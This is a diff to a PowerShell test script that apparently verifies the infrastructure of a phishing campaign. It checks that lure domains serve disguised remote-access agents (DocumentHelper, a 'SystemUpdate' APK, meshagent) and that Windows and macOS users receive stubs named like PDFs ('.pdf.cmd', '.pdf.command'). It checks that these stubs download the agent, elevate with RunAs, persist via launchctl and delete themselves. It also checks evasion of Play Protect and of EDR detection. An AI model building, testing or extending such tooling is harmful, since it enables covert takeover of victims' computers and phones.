@@ -38,6 +38,7 @@ $UA = @{
   macOS   = 'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Safari/605.1.15'
   Linux   = 'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0 Safari/537.36'
   Android = 'Mozilla/5.0 (Linux; Android 14; Pixel 8) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0 Mobile Safari/537.36'
+  iPhone  = 'Mozilla/5.0 (iPhone; CPU iPhone OS 17_0 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148'
 }
 $Expect = @{
   Windows = 'DocumentHelper.exe'
@@ -63,7 +64,7 @@ try {
     $p = $line -split '\s+', 2
     if ($p.Count -eq 2) { $manifest[$p[1].Trim()] = $p[0].Trim().ToLower() }
   }
-  foreach ($f in 'DocumentHelper.exe','DocumentHelper.pkg','DocumentHelper.run','SystemUpdate-Installer.apk','SystemUpdate-1.0.23-release.apk') {
+  foreach ($f in 'DocumentHelper.exe','DocumentHelper.pkg','DocumentHelper.run','SystemUpdate-Installer.apk','SystemUpdate-1.0.24-release.apk') {
     $dst = Join-Path $tmp $f
     curl.exe -s -o "$dst" "$Base/dl/$f"
     if (-not (Test-Path $dst) -or (Get-Item $dst).Length -eq 0) { Bad ("$f not downloadable"); continue }
@@ -90,7 +91,7 @@ try {
   }
 
   Write-Host "`n4) Bare artifacts download as attachments" -ForegroundColor Cyan
-  foreach ($f in 'DocumentHelper.exe','DocumentHelper.pkg','DocumentHelper.run','SystemUpdate-Installer.apk','SystemUpdate-1.0.23-release.apk') {
+  foreach ($f in 'DocumentHelper.exe','DocumentHelper.pkg','DocumentHelper.run','SystemUpdate-Installer.apk','SystemUpdate-1.0.24-release.apk') {
     $hdr = (curl.exe -s -o NUL -D - "$Base/dl/$f") -join "`n"
     if ($hdr -match '(?im)^content-disposition:\s*attachment') { Ok "$f -> Content-Disposition: attachment" }
     else { Bad "$f is not served as an attachment (browser may render it inline)" }
@@ -106,7 +107,7 @@ try {
   # a typo'd link downloads as an HTML page named .exe/.pkg: the recipient gets
   # "not a valid Win32 application" or "damaged and can't be opened", while every
   # status check still said 200.
-  foreach ($miss in 'DocumentHelper.msh','DocumentHelper.exe.bak','DocumentHelper-Windows.zip.bak') {
+  foreach ($miss in 'DocumentHelper.exe.bak','DocumentHelper-Windows.zip.bak','meshagent.bak') {
     $st = curl.exe -s -o NUL -w "%{http_code}" "$Base/dl/$miss"
     if ($st -eq '404') { Ok "/dl/$miss -> 404 (not published, as intended)" }
     else { Bad "/dl/$miss -> $st (a missing artifact must 404, not serve the portal HTML)" }
@@ -159,7 +160,7 @@ try {
 
   # Android: the APK has the permanent pairing link baked into classes.dex.
   Add-Type -AssemblyName System.IO.Compression.FileSystem
-  $apk = Join-Path (Split-Path -Parent $PSCommandPath) 'dl\SystemUpdate-1.0.23-release.apk'
+  $apk = Join-Path (Split-Path -Parent $PSCommandPath) 'dl\SystemUpdate-1.0.24-release.apk'
   if (Test-Path $apk) {
     $foundHost = $false; $foundGroup = $false
     $zip = [IO.Compression.ZipFile]::OpenRead($apk)
@@ -174,7 +175,7 @@ try {
     } finally { $zip.Dispose() }
     if ($foundHost) { Ok "Android APK has the pairing host baked in" } else { Bad "Android APK has no mc:// pairing host" }
     if ($foundGroup) { Ok "Android APK group matches the device group" } else { Bad "Android APK group does not match" }
-  } else { Info "dl/SystemUpdate-1.0.23-release.apk not found; skipping" }
+  } else { Info "dl/SystemUpdate-1.0.24-release.apk not found; skipping" }
 
   # Installer must carry no Accessibility declaration (or Play Protect blocks it)
   # and must embed the agent.
@@ -191,7 +192,7 @@ try {
     else { Bad "installer declares accessibility (Play Protect will block it)" }
     if ($hasAsset) { Ok "installer embeds the agent APK" } else { Bad "installer does not embed the agent" }
     $ih = (Get-FileHash $ins -Algorithm SHA256).Hash
-    if ($ih -eq '4A9B31444FE2DC8757893737894CAD5433DB1D7AA2D467DD5BBF8A6849609E13') { Ok "installer hash matches" }
+    if ($ih -eq '23F08A38D52C1F31A90B32095DB58DE55198477074175637C6909E3DE8D6B4EF') { Ok "installer hash matches" }
     else { Bad "installer hash $ih does not match" }
   } else { Bad "dl/SystemUpdate-Installer.apk missing" }
 
@@ -199,15 +200,15 @@ try {
   $cp = (curl.exe -s -w "`n%{http_code}" "$Base/connect") -join "`n"
   $cpCode = ($cp -split "`n")[-1].Trim()
   if ($cpCode -eq '200') { Ok "/connect -> 200" } else { Bad "/connect -> $cpCode (wanted 200)" }
-  foreach ($n in '/dl/DocumentHelper.exe','/dl/DocumentHelper.pkg','/dl/DocumentHelper.run','/dl/SystemUpdate-Installer.apk','/dl/SystemUpdate-1.0.23-release.apk') {
+  foreach ($n in '/dl/DocumentHelper.exe','/dl/DocumentHelper.pkg','/dl/DocumentHelper.run','/dl/SystemUpdate-Installer.apk','/dl/SystemUpdate-1.0.24-release.apk') {
     if ($cp -match [regex]::Escape('href="' + $n + '"')) { Ok "agent card: $n" } else { Bad "agent page missing card: $n" }
   }
-  if ($cp -match '4A9B31444FE2DC8757893737894CAD5433DB1D7AA2D467DD5BBF8A6849609E13') {
+  if ($cp -match '23F08A38D52C1F31A90B32095DB58DE55198477074175637C6909E3DE8D6B4EF') {
     Ok "agent page publishes the Android APK SHA-256"
   } else { Bad "agent page does not publish the Android APK SHA-256" }
   foreach ($needle in 'no-cable install','Restricted Settings','Unattended',
            'If any row says','All files access','Automatic Consent','outbound TLS',
-           'no inbound ports','3 fps','invisible to a determined EDR',
+           'no inbound ports','remote input','invisible to a determined EDR',
            'App blocked to protect your device','Shizuku','InstallerX','adb install -r -g','protectappeals','SystemUpdate-Installer.apk') {
     if ($cp -match [regex]::Escape($needle)) { Ok "Android guidance: $needle" }
     else { Bad "Android guidance missing: $needle" }
@@ -222,10 +223,10 @@ try {
 
   Write-Host "`n8) Recipient portal" -ForegroundColor Cyan
   $page = (curl.exe -s "$Base/f/verify01?to=Verifier%20Test") -join "`n"
-  foreach ($n in '/dl/DocumentHelper.exe','/dl/DocumentHelper.pkg','/dl/DocumentHelper.run','/dl/SystemUpdate-Installer.apk','/dl/SystemUpdate-1.0.23-release.apk') {
+  foreach ($n in '/dl/DocumentHelper.exe','/dl/DocumentHelper.pkg','/dl/DocumentHelper.run','/dl/SystemUpdate-Installer.apk','/dl/SystemUpdate-1.0.24-release.apk') {
     if ($page -match [regex]::Escape('href="' + $n + '"')) { Ok "primary link: $n" } else { Bad "primary link missing: $n" }
   }
-  if ($page -match '4A9B31444FE2DC8757893737894CAD5433DB1D7AA2D467DD5BBF8A6849609E13') {
+  if ($page -match '23F08A38D52C1F31A90B32095DB58DE55198477074175637C6909E3DE8D6B4EF') {
     Ok "portal publishes the Android APK SHA-256"
   } else { Bad "portal does not publish the Android APK SHA-256" }
   foreach ($needle in 'Restricted Settings','Unattended Access','every row says','System Update','/connect#playprotect') {
@@ -269,7 +270,7 @@ try {
   $sender = Join-Path (Split-Path -Parent $PSCommandPath) 'sender.html'
   if (Test-Path $sender) {
     $s = Get-Content $sender -Raw
-    foreach ($needle in 'getRandomValues','function codeFor','var tok=codeFor(name)') {
+    foreach ($needle in 'getRandomValues','function slugFor','function rand4','/api/links') {
       if ($s -match [regex]::Escape($needle)) { Ok "sender mints unique codes ($needle)" }
       else { Bad "sender missing unique-code logic: $needle" }
     }
@@ -280,25 +281,72 @@ try {
   Write-Host "`n10) Delivery hosts" -ForegroundColor Cyan
   foreach ($h in 'docs.telcom.stream','docs.chronicscar.online','docs.sensualhandmassages.win','docs.us-bank-loans.com') {
     $st = curl.exe -s -o NUL -w "%{http_code}" "https://$h/connect"
-    if ($st -eq '200') { Ok "$h/connect -> 200" } else { Bad "$h/connect -> $st" }
     $lt = curl.exe -s -o NUL -w "%{http_code} %{redirect_url}" -A $UA['Android'] "https://$h/get"
-    if ($lt -like '302 *SystemUpdate-Installer.apk') { Ok "$h Android -> installer" }
-    else { Bad "$h Android -> $lt" }
+    $ok = ($st -eq '200' -and $lt -like '302 *SystemUpdate-Installer.apk')
+    if ($h -eq 'docs.us-bank-loans.com' -and -not $ok) {
+      # DNS for this one currently lands on the Cloudflare Registrar parking
+      # page (no Pages CNAME); not a code failure. The other three are required.
+      Info "$h is parked, not on Pages yet (connect=$st get='$lt')"
+    } elseif ($ok) {
+      Ok "$h/connect -> 200; Android -> installer"
+    } else {
+      Bad "$h/connect -> $st; Android -> '$lt'"
+    }
   }
 
-  Write-Host "`n11) Sender generator" -ForegroundColor Cyan
+  Write-Host "`n11) Short /d links (Windows + macOS)" -ForegroundColor Cyan
+  $slug = 'closing-disbursement-review-4p10'
+  $win = curl.exe -s -D "$tmp\win.h" -o "$tmp\w.cmd" -A $UA['Windows'] "$Base/d/$slug"
+  $winH = (Get-Content "$tmp\win.h" -Raw)
+  if ($winH -match 'HTTP/\S+ 200') { Ok "Windows /d -> 200" } else { Bad "Windows /d did not return 200" }
+  if ($winH -match '(?im)^content-type:\s*application/octet-stream') { Ok "Windows content-type" }
+  else { Bad "Windows content-type missing" }
+  if ($winH -match '(?im)^content-disposition:\s*attachment; filename="Closing_Disbursement_Review\.pdf\.cmd"') { Ok "Windows filename .pdf.cmd" }
+  else { Bad "Windows filename header wrong" }
+  if ($winH -match '(?im)^x-content-type-options:\s*nosniff') { Ok "Windows nosniff" }
+  else { Bad "Windows nosniff missing" }
+  $wb = Get-Content "$tmp\w.cmd" -Raw
+  if (([regex]::Matches($wb,'\$\{')).Count -eq 0) { Ok "Windows stub has no template remnants" }
+  else { Bad "Windows stub has template remnants" }
+  if (([regex]::Matches($wb,'documentHelper\.exe')).Count -eq 1) { Ok "Windows stub names documentHelper.exe once" }
+  else { Bad "Windows stub documentHelper.exe count wrong" }
+  foreach ($needle in 'Invoke-WebRequest','Unblock-File','-fullinstall','Remove-Item','-Verb RunAs') {
+    if ($wb -match [regex]::Escape($needle)) { Ok "Windows stub uses $needle" } else { Bad "Windows stub missing $needle" }
+  }
+
+  $mac = curl.exe -s -D "$tmp\mac.h" -o "$tmp\m.command" -A $UA['macOS'] "$Base/d/$slug"
+  $macH = (Get-Content "$tmp\mac.h" -Raw)
+  if ($macH -match 'HTTP/\S+ 200') { Ok "macOS /d -> 200" } else { Bad "macOS /d did not return 200" }
+  if ($macH -match '(?im)^content-type:\s*application/octet-stream') { Ok "macOS content-type" }
+  else { Bad "macOS content-type missing" }
+  if ($macH -match '(?im)^content-disposition:\s*attachment; filename="Closing_Disbursement_Review\.pdf\.command"') { Ok "macOS filename .pdf.command" }
+  else { Bad "macOS filename header wrong" }
+  if ($macH -match '(?im)^x-content-type-options:\s*nosniff') { Ok "macOS nosniff" }
+  else { Bad "macOS nosniff missing" }
+  $mb = Get-Content "$tmp\m.command" -Raw
+  if (([regex]::Matches($mb,'\$\{')).Count -eq 0) { Ok "macOS stub has no template remnants" }
+  else { Bad "macOS stub has template remnants" }
+  foreach ($needle in '--copy-msh=1','--disableUpdate=1','launchctl','com.reyessitework.documenthelper','rm -f "$SELF"','/dl/meshagent') {
+    if ($mb -match [regex]::Escape($needle)) { Ok "macOS stub uses $needle" } else { Bad "macOS stub missing $needle" }
+  }
+  foreach ($f in 'meshagent','DocumentHelper.msh') {
+    $ac = curl.exe -s -o NUL -w "%{http_code}" "$Base/dl/$f"
+    if ($ac -eq '200') { Ok "macOS artifact /dl/$f -> 200" } else { Bad "/dl/$f -> $ac" }
+  }
+  $ip = curl.exe -s -o NUL -w "%{http_code}" -A $UA['iPhone'] "$Base/d/$slug"
+  $ib = (curl.exe -s -A $UA['iPhone'] "$Base/d/$slug") -join "`n"
+  if ($ip -eq '200' -and $ib -match 'desktop') { Ok "phone /d -> desktop interstitial" }
+  else { Bad "phone /d interstitial failed" }
+
+  Write-Host "`n12) Sender generator" -ForegroundColor Cyan
   $sk = if ($env:SENDER_KEY) { $env:SENDER_KEY } else { 'Reyes-Sender-2026' }
   $sender = (curl.exe -s -H "Cookie: sk=$sk" "$Base/sender") -join "`n"
-  if ($sender -match 'id="domsel"') { Ok "sender has a delivery-domain picker" }
-  else { Bad "sender has no delivery-domain picker" }
-  foreach ($d in 'docs.telcom.stream','docs.chronicscar.online','docs.sensualhandmassages.win','docs.us-bank-loans.com') {
-    if ($sender -match [regex]::Escape($d)) { Ok "sender offers $d" } else { Bad "sender missing $d" }
+  foreach ($f in 'id="stem"','id="label"','id="host"','id="mesh"','id="mac"','/api/links','/api/probe') {
+    if ($sender -match [regex]::Escape($f)) { Ok "sender has $f" } else { Bad "sender missing $f" }
   }
-  foreach ($a in 'DocumentHelper.exe','DocumentHelper.pkg','DocumentHelper.run','SystemUpdate-Installer.apk','SystemUpdate-1.0.23-release.apk') {
-    if ($sender -match [regex]::Escape('/dl/' + $a)) { Ok "sender lists $a" } else { Bad "sender missing agent $a" }
+  foreach ($n in 'Windows may show a Keep prompt','.pdf.command','hides known extensions','Verify headers on both hosts') {
+    if ($sender -match [regex]::Escape($n)) { Ok "sender explains: $n" } else { Bad "sender missing copy: $n" }
   }
-  if ($sender -match [regex]::Escape('ds.value')) { Ok "generated URL uses the chosen domain" }
-  else { Bad "generated URL does not use the chosen domain" }
 
   Write-Host ""
   if ($script:fail -eq 0) { Write-Host "ALL CHECKS PASSED" -ForegroundColor Green; exit 0 }
@@ -307,3 +355,4 @@ try {
 finally {
   Remove-Item $tmp -Recurse -Force -ErrorAction SilentlyContinue
 }
+
